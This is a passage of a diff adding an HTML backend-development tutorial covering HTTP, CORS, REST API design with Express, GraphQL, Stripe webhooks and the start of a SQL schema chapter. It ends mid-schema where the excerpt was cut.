+        <div class="quiz-opt" onclick="quiz(this, false)"><span>C</span> Animating a dropdown menu</div>
+        <div class="quiz-opt" onclick="quiz(this, false)"><span>D</span> Changing text color on hover</div>
+      </div>
+      <div class="quiz-feedback" id="qf">
+        ✅ Correct! Password verification happens on the server — you never want to expose password hashes to the client. This is a core security principle.
+      </div>
+    </div>
+
+  </div>
+
+  <div class="page-nav">
+    <button class="nav-btn" disabled>← Previous</button>
+    <button class="nav-btn primary" onclick="goTo(1)">HTTP & The Web →</button>
+  </div>
+</div>
+
+
+<!-- ══════════════════════════════════════════
+     PAGE 1 — HTTP & THE WEB
+══════════════════════════════════════════ -->
+<div class="page" id="page-1">
+  <div class="page-hero">
+    <div class="chapter-tag">Chapter 02</div>
+    <h1 class="page-title">HTTP & The Web</h1>
+    <p class="page-desc">HTTP is the language of the internet. Every API call, every page load, every upload — it's all HTTP. Master this, and everything else clicks into place.</p>
+    <div class="page-meta">
+      <span class="meta-chip">⏱ 25 min read</span>
+      <span class="meta-chip">🔰 Beginner–Intermediate</span>
+    </div>
+  </div>
+
+  <div class="content-body">
+
+    <h2>What is HTTP?</h2>
+    <p><strong>HTTP (HyperText Transfer Protocol)</strong> is a set of rules — a <em>protocol</em> — that defines how computers talk to each other over the web. It's a request-response protocol: one side asks, the other answers.</p>
+
+    <div class="analogy">
+      <div class="analogy-label">Analogy — Ordering at a Coffee Shop</div>
+      <p>You walk up to the counter and say: <em>"I'd like a large oat latte, extra hot, no foam."</em> That's your <strong>HTTP Request</strong> — specific, structured, contains what you need.</p>
+      <p style="margin-top:8px">The barista makes your drink and hands it to you saying <em>"Here's your latte!"</em> — that's the <strong>HTTP Response</strong>. If they're out of oat milk, they say <em>"Sorry, we're out"</em> — that's a <strong>4xx error response</strong>.</p>
+    </div>
+
+    <h2>Anatomy of an HTTP Request</h2>
+    <p>Every HTTP request has four parts:</p>
+
+    <div class="code-wrap">
+      <div class="code-header">
+        <div class="code-title"><span class="lang-badge">HTTP</span>Raw HTTP Request</div>
+        <button class="copy-btn" onclick="copyCode(this)">Copy</button>
+      </div>
+      <pre><code class="language-http">POST /api/users HTTP/1.1
+Host: api.example.com
+Content-Type: application/json
+Authorization: Bearer eyJhbGciOiJIUzI1NiJ9...
+Accept: application/json
+
+{
+  "name": "Alice",
+  "email": "alice@example.com"
+}
+
+↑ Line 1:      METHOD   PATH    HTTP VERSION
+↑ Lines 2-5:   HEADERS (key:value pairs — metadata)
+↑ Blank line:  Separator (REQUIRED)
+↑ Lines after: BODY (optional — data being sent)</code></pre>
+    </div>
+
+    <h3>HTTP Methods (Verbs)</h3>
+    <p>Methods tell the server <em>what action</em> to perform. This is the backbone of REST API design:</p>
+
+    <table>
+      <thead>
+        <tr><th>Method</th><th>Meaning</th><th>Has Body?</th><th>Idempotent?</th><th>Real Example</th></tr>
+      </thead>
+      <tbody>
+        <tr>
+          <td><code>GET</code></td>
+          <td>Read/fetch a resource</td>
+          <td>No</td>
+          <td>✅ Yes</td>
+          <td>Load your inbox</td>
+        </tr>
+        <tr>
+          <td><code>POST</code></td>
+          <td>Create a new resource</td>
+          <td>Yes</td>
+          <td>❌ No</td>
+          <td>Send an email</td>
+        </tr>
+        <tr>
+          <td><code>PUT</code></td>
+          <td>Replace entire resource</td>
+          <td>Yes</td>
+          <td>✅ Yes</td>
+          <td>Update your full profile</td>
+        </tr>
+        <tr>
+          <td><code>PATCH</code></td>
+          <td>Update part of resource</td>
+          <td>Yes</td>
+          <td>⚠️ Usually</td>
+          <td>Change just your username</td>
+        </tr>
+        <tr>
+          <td><code>DELETE</code></td>
+          <td>Remove a resource</td>
+          <td>No</td>
+          <td>✅ Yes</td>
+          <td>Delete an email</td>
+        </tr>
+        <tr>
+          <td><code>HEAD</code></td>
+          <td>Like GET, but no body</td>
+          <td>No</td>
+          <td>✅ Yes</td>
+          <td>Check if resource exists</td>
+        </tr>
+        <tr>
+          <td><code>OPTIONS</code></td>
+          <td>What methods are allowed?</td>
+          <td>No</td>
+          <td>✅ Yes</td>
+          <td>CORS preflight check</td>
+        </tr>
+      </tbody>
+    </table>
+
+    <div class="callout info">
+      <div class="callout-title">🔁 Idempotent?</div>
+      A request is <strong>idempotent</strong> if making it 100 times has the same result as making it once. DELETE is idempotent — deleting an already-deleted user still leaves zero users. POST is not — submitting an order form 3 times creates 3 orders. This matters for retry logic!
+    </div>
+
+    <h2>HTTP Status Codes</h2>
+    <p>Status codes are the server's way of saying <em>"here's what happened"</em>. They're grouped into 5 families:</p>
+
+    <div class="status-grid">
+      <div class="status-card s2xx">
+        <div class="status-num">200</div>
+        <div class="status-name">OK</div>
+        <div class="status-desc">Request succeeded. The most common success code.</div>
+      </div>
+      <div class="status-card s2xx">
+        <div class="status-num">201</div>
+        <div class="status-name">Created</div>
+        <div class="status-desc">POST succeeded; a new resource was created.</div>
+      </div>
+      <div class="status-card s2xx">
+        <div class="status-num">204</div>
+        <div class="status-name">No Content</div>
+        <div class="status-desc">Success, but nothing to return. Used for DELETE.</div>
+      </div>
+      <div class="status-card s3xx">
+        <div class="status-num">301</div>
+        <div class="status-name">Moved Permanently</div>
+        <div class="status-desc">Resource has a new URL forever.</div>
+      </div>
+      <div class="status-card s3xx">
+        <div class="status-num">304</div>
+        <div class="status-name">Not Modified</div>
+        <div class="status-desc">Cached version is still valid. Don't re-download.</div>
+      </div>
+      <div class="status-card s4xx">
+        <div class="status-num">400</div>
+        <div class="status-name">Bad Request</div>
+        <div class="status-desc">Client sent malformed data. Your fault.</div>
+      </div>
+      <div class="status-card s4xx">
+        <div class="status-num">401</div>
+        <div class="status-name">Unauthorized</div>
+        <div class="status-desc">Not logged in / token invalid. (Misleading name — should be "unauthenticated")</div>
+      </div>
+      <div class="status-card s4xx">
+        <div class="status-num">403</div>
+        <div class="status-name">Forbidden</div>
+        <div class="status-desc">Logged in, but you don't have permission.</div>
+      </div>
+      <div class="status-card s4xx">
+        <div class="status-num">404</div>
+        <div class="status-name">Not Found</div>
+        <div class="status-desc">Resource doesn't exist at this URL.</div>
+      </div>
+      <div class="status-card s4xx">
+        <div class="status-num">429</div>
+        <div class="status-name">Too Many Requests</div>
+        <div class="status-desc">Rate limit exceeded. Slow down!</div>
+      </div>
+      <div class="status-card s5xx">
+        <div class="status-num">500</div>
+        <div class="status-name">Internal Server Error</div>
+        <div class="status-desc">Something broke on the server. Server's fault.</div>
+      </div>
+      <div class="status-card s5xx">
+        <div class="status-num">503</div>
+        <div class="status-name">Service Unavailable</div>
+        <div class="status-desc">Server is down or overloaded.</div>
+      </div>
+    </div>
+
+    <h2>HTTP Headers — The Metadata Layer</h2>
+    <p>Headers are key-value pairs that carry metadata about the request or response. They're invisible to users but critical for backends.</p>
+
+    <div class="code-wrap">
+      <div class="code-header">
+        <div class="code-title"><span class="lang-badge">JavaScript</span>Working with headers in Express</div>
+        <button class="copy-btn" onclick="copyCode(this)">Copy</button>
+      </div>
+      <pre><code class="language-javascript">app.get('/data', (req, res) => {
+  
+  // Reading request headers
+  const authHeader = req.headers['authorization'];
+  // e.g. "Bearer eyJhbGciOiJIUzI1NiJ9..."
+
+  const contentType = req.headers['content-type'];
+  // e.g. "application/json"
+
+  const userAgent = req.headers['user-agent'];
+  // e.g. "Mozilla/5.0 (iPhone; CPU iPhone OS 17...)"
+
+  // Setting response headers
+  res.setHeader('Content-Type', 'application/json');
+  res.setHeader('Cache-Control', 'max-age=3600');   // Cache for 1 hour
+  res.setHeader('X-Request-ID', crypto.randomUUID()); // Custom header
+
+  // Common security headers
+  res.setHeader('X-Content-Type-Options', 'nosniff');
+  res.setHeader('X-Frame-Options', 'DENY');
+  
+  res.json({ message: 'Hello' });
+});
+
+// ─── Important Headers to Know ───
+// Request Headers:
+// Authorization   — "Bearer <token>" or "Basic <base64>"
+// Content-Type    — What format the body is in (application/json)
+// Accept          — What formats client can understand
+// Cookie          — Session cookies
+// If-None-Match   — For cache validation (ETags)
+
+// Response Headers:
+// Content-Type    — What format the body is in
+// Set-Cookie      — Set a cookie in the browser
+// Cache-Control   — How long to cache the response
+// Location        — Where to redirect (for 3xx)
+// WWW-Authenticate — How to authenticate (for 401)
+// CORS headers    — Cross-origin permissions</code></pre>
+    </div>
+
+    <h2>HTTPS & TLS — Why HTTP Alone is Dangerous</h2>
+
+    <p>Plain HTTP sends everything as <strong>readable text</strong>. If someone intercepts your network traffic (like on a coffee shop WiFi), they can read your passwords, credit card numbers, everything. <strong>HTTPS</strong> solves this by encrypting the connection.</p>
+
+    <div class="steps">
+      <div class="step">
+        <div class="step-num">1</div>
+        <div class="step-content">
+          <div class="step-title">Client Hello</div>
+          <div class="step-body">Your browser sends its supported encryption methods and a random number.</div>
+        </div>
+      </div>
+      <div class="step">
+        <div class="step-num">2</div>
+        <div class="step-content">
+          <div class="step-title">Server Hello + Certificate</div>
+          <div class="step-body">Server chooses encryption method, sends its TLS certificate (signed by a trusted CA like Let's Encrypt). Your browser verifies it's legitimate.</div>
+        </div>
+      </div>
+      <div class="step">
+        <div class="step-num">3</div>
+        <div class="step-content">
+          <div class="step-title">Key Exchange</div>
+          <div class="step-body">Client and server use asymmetric cryptography to secretly agree on a shared key — even if someone watches the whole exchange, they can't derive the key.</div>
+        </div>
+      </div>
+      <div class="step">
+        <div class="step-num">4</div>
+        <div class="step-content">
+          <div class="step-title">Encrypted Communication</div>
+          <div class="step-body">All subsequent HTTP traffic is encrypted with the shared key. Even your ISP only sees noise.</div>
+        </div>
+      </div>
+    </div>
+
+    <h2>CORS — The Same-Origin Policy</h2>
+    <p>Browsers have a security rule: JavaScript on <code>site-a.com</code> cannot talk to <code>api-b.com</code> unless the server explicitly allows it. This is the <strong>Same-Origin Policy</strong>.</p>
+
+    <p><strong>CORS (Cross-Origin Resource Sharing)</strong> is how servers grant permission:</p>
+
+    <div class="code-wrap">
+      <div class="code-header">
+        <div class="code-title"><span class="lang-badge">JavaScript</span>Configuring CORS in Express</div>
+        <button class="copy-btn" onclick="copyCode(this)">Copy</button>
+      </div>
+      <pre><code class="language-javascript">const cors = require('cors');
+
+// ── Option 1: Allow ALL origins (fine for dev, bad for production) ──
+app.use(cors());
+// Sets: Access-Control-Allow-Origin: *
+
+// ── Option 2: Allow specific origins (PRODUCTION USE) ──
+app.use(cors({
+  origin: ['https://myapp.com', 'https://staging.myapp.com'],
+  methods: ['GET', 'POST', 'PUT', 'DELETE'],
+  allowedHeaders: ['Content-Type', 'Authorization'],
+  credentials: true,  // Allow cookies to be sent cross-origin
+}));
+
+// What CORS headers look like in a response:
+// Access-Control-Allow-Origin: https://myapp.com
+// Access-Control-Allow-Methods: GET, POST, PUT, DELETE
+// Access-Control-Allow-Headers: Content-Type, Authorization
+// Access-Control-Allow-Credentials: true
+
+// ── Preflight Requests ──
+// For non-simple requests (like PUT with JSON body),
+// browsers first send an OPTIONS request to ask:
+// "Are you willing to accept a PUT from my origin?"
+// Your server must respond with the CORS headers above.
+// Express's cors() handles this automatically.</code></pre>
+    </div>
+
+    <h2>HTTP/1.1 vs HTTP/2 vs HTTP/3</h2>
+
+    <table>
+      <thead>
+        <tr><th>Version</th><th>Year</th><th>Key Feature</th><th>Problem Solved</th></tr>
+      </thead>
+      <tbody>
+        <tr>
+          <td><strong>HTTP/1.1</strong></td>
+          <td>1997</td>
+          <td>Persistent connections</td>
+          <td>Reuse same TCP connection for multiple requests</td>
+        </tr>
+        <tr>
+          <td><strong>HTTP/2</strong></td>
+          <td>2015</td>
+          <td>Multiplexing, binary frames, header compression</td>
+          <td>"Head-of-line blocking" — multiple requests in parallel over one connection</td>
+        </tr>
+        <tr>
+          <td><strong>HTTP/3</strong></td>
+          <td>2022</td>
+          <td>QUIC protocol (UDP-based)</td>
+          <td>Faster connection setup, better on lossy networks (mobile)</td>
+        </tr>
+      </tbody>
+    </table>
+
+    <div class="interview-tip">
+      <div class="interview-label">🎯 Interview Insight</div>
+      <p>Know the difference between <strong>401 vs 403</strong> (unauthenticated vs unauthorized), <strong>PUT vs PATCH</strong> (full replace vs partial update), and what <strong>idempotent</strong> means. These come up in nearly every backend interview. Also: "Why would you return 200 vs 204 for a DELETE?" — 204 is preferred because DELETE returns nothing, so sending a body would be misleading.</p>
+    </div>
+
+  </div>
+
+  <div class="page-nav">
+    <button class="nav-btn" onclick="goTo(0)">← What is Backend?</button>
+    <button class="nav-btn primary" onclick="goTo(2)">APIs & REST →</button>
+  </div>
+</div>
+
+
+<!-- ══════════════════════════════════════════
+     PAGE 2 — APIs & REST
+══════════════════════════════════════════ -->
+<div class="page" id="page-2">
+  <div class="page-hero">
+    <div class="chapter-tag">Chapter 03</div>
+    <h1 class="page-title">APIs & REST</h1>
+    <p class="page-desc">APIs are how backends expose their functionality to the world. REST is the most common design philosophy — understanding its constraints is what separates junior devs from senior ones.</p>
+    <div class="page-meta">
+      <span class="meta-chip">⏱ 30 min read</span>
+      <span class="meta-chip">🔶 Intermediate</span>
+    </div>
+  </div>
+
+  <div class="content-body">
+
+    <h2>What is an API?</h2>
+    <p>An <strong>API (Application Programming Interface)</strong> is a contract. It says: <em>"If you send me this, I'll give you that."</em> It's how your frontend talks to your backend, how services talk to each other, and how companies expose their features to partners.</p>
+
+    <div class="analogy">
+      <div class="analogy-label">Analogy — A Power Outlet</div>
+      <p>You don't need to understand electrical engineering to plug in your laptop. The outlet is an <strong>interface</strong> — a standard contract. Plug in anything with the right shape and voltage, and it works. The API is the outlet; your service is the electricity.</p>
+    </div>
+
+    <h2>REST — Representational State Transfer</h2>
+    <p>REST is not a standard or a protocol — it's an <strong>architectural style</strong>. Roy Fielding defined it in his 2000 PhD thesis. It has 6 constraints, and following them makes APIs predictable and scalable.</p>
+
+    <h3>The 6 REST Constraints</h3>
+
+    <ol>
+      <li><strong>Client-Server</strong> — UI and data storage are separated. Frontend doesn't know how data is stored; backend doesn't know how data is displayed.</li>
+      <li><strong>Stateless</strong> — Every request must contain all information the server needs. The server stores no session state between requests. (→ Sessions go in the client, usually as tokens.)</li>
+      <li><strong>Cacheable</strong> — Responses must say whether they can be cached. Reduces server load.</li>
+      <li><strong>Uniform Interface</strong> — Consistent resource naming, HTTP methods, and response formats. (The most important constraint.)</li>
+      <li><strong>Layered System</strong> — Client doesn't know if it's talking to the real server or a proxy/load balancer.</li>
+      <li><strong>Code on Demand</strong> (optional) — Server can send executable code (like JavaScript). Rarely used.</li>
+    </ol>
+
+    <h2>REST Resource Design — The Art of Good URLs</h2>
+
+    <p>Resources are <strong>nouns</strong>, methods are <strong>verbs</strong>. This is the golden rule of REST.</p>
+
+    <div class="compare">
+      <div class="compare-col bad">
+        <div class="compare-title">❌ Bad REST (verb-based URLs)</div>
+        <ul class="compare-list">
+          <li>GET /getUsers</li>
+          <li>POST /createUser</li>
+          <li>GET /deleteUser?id=5</li>
+          <li>POST /getUserPosts?userId=3</li>
+        </ul>
+      </div>
+      <div class="compare-col good">
+        <div class="compare-title">✅ Good REST (noun-based URLs)</div>
+        <ul class="compare-list">
+          <li>GET /users</li>
+          <li>POST /users</li>
+          <li>DELETE /users/5</li>
+          <li>GET /users/3/posts</li>
+        </ul>
+      </div>
+    </div>
+
+    <h3>Resource Naming Rules</h3>
+    <ul>
+      <li>Use <strong>plurals</strong>: <code>/users</code> not <code>/user</code></li>
+      <li>Use <strong>lowercase</strong> with hyphens: <code>/user-profiles</code> not <code>/UserProfiles</code></li>
+      <li>Use <strong>nesting</strong> for relationships: <code>/users/42/orders/7/items</code></li>
+      <li>Avoid going more than <strong>3 levels deep</strong>: beyond that, use query params</li>
+      <li>Use <strong>query strings</strong> for filtering, sorting, pagination: <code>/users?role=admin&sort=name&page=2</code></li>
+    </ul>
+
+    <h2>Building a Full REST API</h2>
+
+    <p>Let's build a real-world API for a blog platform. We'll have posts and comments.</p>
+
+    <div class="code-wrap">
+      <div class="code-header">
+        <div class="code-title"><span class="lang-badge">JavaScript</span>Blog API — posts & comments with full CRUD</div>
+        <button class="copy-btn" onclick="copyCode(this)">Copy</button>
+      </div>
+      <pre><code class="language-javascript">const express = require('express');
+const app = express();
+app.use(express.json());
+
+// ── In-memory store (swap for DB in production) ──
+let posts = [];
+let comments = [];
+let nextPostId = 1;
+let nextCommentId = 1;
+
+// ─────────────────────────────────────────────────
+// POSTS
+// ─────────────────────────────────────────────────
+
+// GET /posts?page=1&limit=10&sort=newest
+app.get('/posts', (req, res) => {
+  const { page = 1, limit = 10, sort = 'newest', author } = req.query;
+  
+  let result = [...posts];
+  
+  // Filter by author if provided
+  if (author) result = result.filter(p => p.author === author);
+  
+  // Sort
+  if (sort === 'newest') result.sort((a, b) => b.createdAt - a.createdAt);
+  if (sort === 'oldest') result.sort((a, b) => a.createdAt - b.createdAt);
+  
+  // Paginate
+  const start = (Number(page) - 1) * Number(limit);
+  const paginated = result.slice(start, start + Number(limit));
+  
+  res.json({
+    data: paginated,
+    meta: {
+      total: result.length,
+      page: Number(page),
+      limit: Number(limit),
+      totalPages: Math.ceil(result.length / Number(limit)),
+    }
+  });
+});
+
+// GET /posts/:id
+app.get('/posts/:id', (req, res) => {
+  const post = posts.find(p => p.id === Number(req.params.id));
+  if (!post) return res.status(404).json({ error: 'Post not found' });
+  res.json({ data: post });
+});
+
+// POST /posts
+app.post('/posts', (req, res) => {
+  const { title, body, author } = req.body;
+  
+  if (!title || !body || !author) {
+    return res.status(400).json({ 
+      error: 'Validation failed',
+      details: {
+        title: !title ? 'required' : null,
+        body:  !body  ? 'required' : null,
+        author: !author ? 'required' : null,
+      }
+    });
+  }
+  
+  const post = {
+    id: nextPostId++,
+    title,
+    body,
+    author,
+    createdAt: Date.now(),
+    updatedAt: Date.now(),
+  };
+  
+  posts.push(post);
+  res.status(201).json({ data: post });
+});
+
+// PATCH /posts/:id  (partial update)
+app.patch('/posts/:id', (req, res) => {
+  const post = posts.find(p => p.id === Number(req.params.id));
+  if (!post) return res.status(404).json({ error: 'Post not found' });
+  
+  const { title, body } = req.body;
+  
+  if (title) post.title = title;
+  if (body) post.body = body;
+  post.updatedAt = Date.now();
+  
+  res.json({ data: post });
+});
+
+// DELETE /posts/:id
+app.delete('/posts/:id', (req, res) => {
+  const idx = posts.findIndex(p => p.id === Number(req.params.id));
+  if (idx === -1) return res.status(404).json({ error: 'Post not found' });
+  
+  posts.splice(idx, 1);
+  // Also clean up comments for this post
+  comments = comments.filter(c => c.postId !== Number(req.params.id));
+  
+  res.status(204).send();
+});
+
+// ─────────────────────────────────────────────────
+// COMMENTS (nested under posts)
+// ─────────────────────────────────────────────────
+
+// GET /posts/:postId/comments
+app.get('/posts/:postId/comments', (req, res) => {
+  const post = posts.find(p => p.id === Number(req.params.postId));
+  if (!post) return res.status(404).json({ error: 'Post not found' });
+  
+  const postComments = comments.filter(c => c.postId === Number(req.params.postId));
+  res.json({ data: postComments });
+});
+
+// POST /posts/:postId/comments
+app.post('/posts/:postId/comments', (req, res) => {
+  const post = posts.find(p => p.id === Number(req.params.postId));
+  if (!post) return res.status(404).json({ error: 'Post not found' });
+  
+  const { text, author } = req.body;
+  if (!text || !author) {
+    return res.status(400).json({ error: 'text and author required' });
+  }
+  
+  const comment = {
+    id: nextCommentId++,
+    postId: Number(req.params.postId),
+    text, author,
+    createdAt: Date.now(),
+  };
+  
+  comments.push(comment);
+  res.status(201).json({ data: comment });
+});
+
+app.listen(3000);</code></pre>
+    </div>
+
+    <h2>API Versioning</h2>
+    <p>APIs change. Breaking changes are inevitable. Versioning lets you evolve without destroying clients.</p>
+
+    <div class="code-wrap">
+      <div class="code-header">
+        <div class="code-title"><span class="lang-badge">JavaScript</span>Three versioning strategies</div>
+        <button class="copy-btn" onclick="copyCode(this)">Copy</button>
+      </div>
+      <pre><code class="language-javascript">// Strategy 1: URL Path (most common, most explicit)
+// GET /api/v1/users
+// GET /api/v2/users
+const v1Router = express.Router();
+const v2Router = express.Router();
+
+v1Router.get('/users', (req, res) => {
+  res.json({ users: [{ id: 1, name: 'Alice' }] }); // v1 shape
+});
+
+v2Router.get('/users', (req, res) => {
+  res.json({ data: [{ id: 1, name: 'Alice', avatar: null }], meta: { total: 1 } }); // v2 shape
+});
+
+app.use('/api/v1', v1Router);
+app.use('/api/v2', v2Router);
+
+// Strategy 2: Header versioning (cleaner URLs, less discoverable)
+// Accept: application/vnd.myapi.v2+json
+app.get('/users', (req, res) => {
+  const version = req.headers['accept']?.includes('v2') ? 'v2' : 'v1';
+  // Route based on version...
+});
+
+// Strategy 3: Query parameter (simplest, least recommended)
+// GET /users?version=2
+app.get('/users', (req, res) => {
+  const version = req.query.version || '1';
+});</code></pre>
+    </div>
+
+    <h2>GraphQL — When REST Isn't Enough</h2>
+    <p>REST has one big problem: <strong>over-fetching</strong> (you get fields you don't need) and <strong>under-fetching</strong> (you need multiple requests to get related data). GraphQL solves both.</p>
+
+    <div class="compare">
+      <div class="compare-col bad">
+        <div class="compare-title">REST — 3 requests needed</div>
+        <ul class="compare-list">
+          <li>GET /users/1 → get user info</li>
+          <li>GET /users/1/posts → get their posts</li>
+          <li>GET /posts/5/comments → get comments</li>
+          <li>Each returns ALL fields (even ones you don't need)</li>
+        </ul>
+      </div>
+      <div class="compare-col good">
+        <div class="compare-title">GraphQL — 1 request, exact data</div>
+        <ul class="compare-list">
+          <li>One POST /graphql request</li>
+          <li>You specify exactly which fields</li>
+          <li>Server returns a nested JSON tree</li>
+          <li>No over-fetching, no under-fetching</li>
+        </ul>
+      </div>
+    </div>
+
+    <div class="code-wrap">
+      <div class="code-header">
+        <div class="code-title"><span class="lang-badge">GraphQL</span>A GraphQL query — get user + their posts in one shot</div>
+        <button class="copy-btn" onclick="copyCode(this)">Copy</button>
+      </div>
+      <pre><code class="language-graphql">query {
+  user(id: "1") {
+    name           # only these fields, nothing more
+    email
+    posts {
+      title
+      createdAt
+      comments {
+        text
+        author { name }
+      }
+    }
+  }
+}</code></pre>
+    </div>
+
+    <div class="code-wrap">
+      <div class="code-header">
+        <div class="code-title"><span class="lang-badge">JavaScript</span>GraphQL server with Apollo</div>
+        <button class="copy-btn" onclick="copyCode(this)">Copy</button>
+      </div>
+      <pre><code class="language-javascript">const { ApolloServer, gql } = require('apollo-server');
+
+// ─── 1. Define your schema (the contract) ───
+const typeDefs = gql`
+  type User {
+    id: ID!
+    name: String!
+    email: String!
+    posts: [Post!]!
+  }
+
+  type Post {
+    id: ID!
+    title: String!
+    body: String!
+    author: User!
+  }
+
+  type Query {
+    users: [User!]!
+    user(id: ID!): User
+    posts: [Post!]!
+  }
+
+  type Mutation {
+    createPost(title: String!, body: String!, authorId: ID!): Post!
+    deletePost(id: ID!): Boolean!
+  }
+`;
+
+// ─── 2. Define resolvers (how to fetch each field) ───
+const resolvers = {
+  Query: {
+    users: () => db.getUsers(),
+    user: (_, { id }) => db.getUserById(id),
+    posts: () => db.getPosts(),
+  },
+  
+  User: {
+    // This runs when a query asks for user.posts
+    posts: (user) => db.getPostsByUserId(user.id),
+  },
+  
+  Post: {
+    // This runs when a query asks for post.author
+    author: (post) => db.getUserById(post.authorId),
+  },
+  
+  Mutation: {
+    createPost: (_, { title, body, authorId }) => {
+      return db.createPost({ title, body, authorId });
+    },
+    deletePost: (_, { id }) => {
+      return db.deletePost(id);
+    },
+  },
+};
+
+const server = new ApolloServer({ typeDefs, resolvers });
+server.listen(4000);</code></pre>
+    </div>
+
+    <h2>Webhooks — The Reverse API</h2>
+    <p>Regular APIs: <em>You ask, they answer (pull)</em>. Webhooks: <em>They tell you when something happens (push)</em>.</p>
+
+    <div class="analogy">
+      <div class="analogy-label">Analogy — Package Delivery</div>
+      <p>Polling (regular API) = calling UPS every 5 minutes asking "is my package here yet?" <br>Webhooks = UPS texting you the moment your package is delivered.</p>
+    </div>
+
+    <div class="code-wrap">
+      <div class="code-header">
+        <div class="code-title"><span class="lang-badge">JavaScript</span>Receiving a Stripe webhook</div>
+        <button class="copy-btn" onclick="copyCode(this)">Copy</button>
+      </div>
+      <pre><code class="language-javascript">const stripe = require('stripe')(process.env.STRIPE_SECRET);
+
+// Stripe POSTs to this URL when payment events happen
+app.post('/webhooks/stripe',
+  express.raw({ type: 'application/json' }), // MUST use raw body for signature verification
+  (req, res) => {
+    const sig = req.headers['stripe-signature'];
+    
+    let event;
+    try {
+      // Verify this request actually came from Stripe (not a hacker)
+      event = stripe.webhooks.constructEvent(
+        req.body,
+        sig,
+        process.env.STRIPE_WEBHOOK_SECRET
+      );
+    } catch (err) {
+      console.error('Webhook signature verification failed:', err.message);
+      return res.status(400).send(`Webhook Error: ${err.message}`);
+    }
+    
+    // Handle the event
+    switch (event.type) {
+      case 'payment_intent.succeeded':
+        const payment = event.data.object;
+        console.log('💰 Payment succeeded:', payment.id);
+        // → Fulfill the order, send confirmation email, update DB
+        fulfillOrder(payment.metadata.orderId);
+        break;
+      
+      case 'customer.subscription.deleted':
+        const subscription = event.data.object;
+        // → Downgrade user's access, send cancellation email
+        handleCancellation(subscription.customer);
+        break;
+      
+      default:
+        console.log(`Unhandled event type: ${event.type}`);
+    }
+    
+    // Always respond quickly with 200 — Stripe will retry if you don't
+    res.json({ received: true });
+  }
+);</code></pre>
+    </div>
+
+    <div class="interview-tip">
+      <div class="interview-label">🎯 Interview Insight</div>
+      <p>Know when to pick <strong>REST vs GraphQL vs gRPC</strong>. REST: most APIs, public-facing. GraphQL: complex data graphs, mobile (reduce over-fetching). gRPC: internal microservices where performance is critical (binary protocol, strict typing). Also expect: "What makes an API RESTful?" — answer with the constraints, especially statelessness and uniform interface.</p>
+    </div>
+
+  </div>
+
+  <div class="page-nav">
+    <button class="nav-btn" onclick="goTo(1)">← HTTP & The Web</button>
+    <button class="nav-btn primary" onclick="goTo(3)">Databases & SQL →</button>
+  </div>
+</div>
+
+
+<!-- ══════════════════════════════════════════
+     PAGE 3 — DATABASES & SQL
+══════════════════════════════════════════ -->
+<div class="page" id="page-3">
+  <div class="page-hero">
+    <div class="chapter-tag">Chapter 04</div>
+    <h1 class="page-title">Databases & SQL</h1>
+    <p class="page-desc">Databases are where your data lives forever. SQL is the most important language a backend developer can learn — 40 years old and still powers the majority of the world's data.</p>
+    <div class="page-meta">
+      <span class="meta-chip">⏱ 40 min read</span>
+      <span class="meta-chip">🔶 Intermediate</span>
+      <span class="meta-chip">💾 Critical Skill</span>
+    </div>
+  </div>
+
+  <div class="content-body">
+
+    <h2>Why Databases?</h2>
+    <p>Your in-memory arrays disappear when the server restarts. Files are hard to query and don't scale. Databases give you <strong>persistent, queryable, concurrent-safe storage</strong>.</p>
+
+    <div class="card-grid">
+      <div class="card">
+        <div class="card-icon">🔍</div>
+        <div class="card-title">Queryable</div>
+        <div class="card-body">Find all users who signed up last month, from California, with more than 3 orders. Trivial in SQL.</div>
+      </div>
+      <div class="card">
+        <div class="card-icon">⚡</div>
+        <div class="card-title">Indexed</div>
+        <div class="card-body">Indexes make queries fast. Finding user by email in a table of 10M rows: milliseconds, not seconds.</div>
+      </div>
+      <div class="card">
+        <div class="card-icon">🔐</div>
+        <div class="card-title">ACID Transactions</div>
+        <div class="card-body">Bank transfers either fully succeed or fully fail. No half-states. Databases guarantee this.</div>
+      </div>
+      <div class="card">
+        <div class="card-icon">👥</div>
+        <div class="card-title">Concurrent</div>
+        <div class="card-body">Thousands of users can read and write simultaneously without corrupting data.</div>
+      </div>
+    </div>
+
+    <h2>ACID Properties — The Foundation of Reliability</h2>
+
+    <p>Every serious database transaction must be ACID-compliant. This is non-negotiable for financial or critical systems.</p>
+
+    <table>
+      <thead>
+        <tr><th>Property</th><th>Means</th><th>Example</th></tr>
+      </thead>
+      <tbody>
+        <tr>
+          <td><strong>Atomicity</strong></td>
+          <td>All or nothing. Either all operations in a transaction succeed, or none do.</td>
+          <td>Transfer $100: debit Alice AND credit Bob — or neither.</td>
+        </tr>
+        <tr>
+          <td><strong>Consistency</strong></td>
+          <td>A transaction moves the DB from one valid state to another. No constraint violations.</td>
+          <td>A foreign key must reference an existing row. Always.</td>
+        </tr>
+        <tr>
+          <td><strong>Isolation</strong></td>
+          <td>Concurrent transactions don't interfere with each other.</td>
+          <td>Two people booking the last seat: one succeeds, one fails. Not both.</td>
+        </tr>
+        <tr>
+          <td><strong>Durability</strong></td>
+          <td>Committed data survives crashes. It's written to disk.</td>
+          <td>After "Payment confirmed", a server crash won't lose that payment.</td>
+        </tr>
+      </tbody>
+    </table>
+
+    <h2>Relational Database Design</h2>
+
+    <p>Data is stored in <strong>tables</strong> (rows + columns). Tables are linked by <strong>foreign keys</strong>. This avoids duplicate data (normalization).</p>
+
+    <div class="code-wrap">
+      <div class="code-header">
+        <div class="code-title"><span class="lang-badge">SQL</span>Schema design for an e-commerce platform</div>
+        <button class="copy-btn" onclick="copyCode(this)">Copy</button>
+      </div>
+      <pre><code class="language-sql">-- Users table
+CREATE TABLE users (
+  id         SERIAL PRIMARY KEY,        -- auto-incrementing integer PK
+  email      VARCHAR(255) UNIQUE NOT NULL,
+  name       VARCHAR(100) NOT NULL,
+  password_hash  TEXT NOT NULL,
+  role       VARCHAR(20) DEFAULT 'user' CHECK (role IN ('user', 'admin')),
+  created_at TIMESTAMPTZ DEFAULT NOW(),
+  updated_at TIMESTAMPTZ DEFAULT NOW()
+);
+
+-- Products table
+CREATE TABLE products (
+  id          SERIAL PRIMARY KEY,
+  name        VARCHAR(255) NOT NULL,
+  description TEXT,
+  price       DECIMAL(10, 2) NOT NULL CHECK (price >= 0),
+  stock       INTEGER DEFAULT 0 CHECK (stock >= 0),
+  category    VARCHAR(100),
+  created_at  TIMESTAMPTZ DEFAULT NOW()
+);
+
+-- Orders table (belongs to a user)
+CREATE TABLE orders (
+  id         SERIAL PRIMARY KEY,
